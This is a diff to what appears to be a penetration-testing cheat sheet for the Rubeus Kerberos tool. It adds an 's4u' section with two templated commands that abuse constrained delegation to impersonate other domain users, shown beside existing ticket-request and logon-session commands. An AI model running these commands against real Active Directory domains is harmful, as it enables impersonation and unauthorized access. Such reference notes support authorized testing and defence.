@@ -74,3 +74,12 @@ Rubeus.exe asktgt /user:<username> /aes256:<aes256 hash> /nowrap
 ```
 Rubeus.exe createnetonly /program:C:\Windows\System32\cmd.exe /domain:<domain> /username:<username> /password:<password> /ticket:<TGT>
 ```
+
+## s4u
+
+```
+Rubeus.exe s4u /user:<user with delegation rights> /rc4:<RC4 hash> /impersonateuser:<user to be impersonated>
+Rubeus.exe s4u /impersonateuser:<user to be impersonated> /msdsspn:<SPN that /user can delegate to> /user:<user with delegation rights> /ticket:<TGT for /user>
+```
+
+
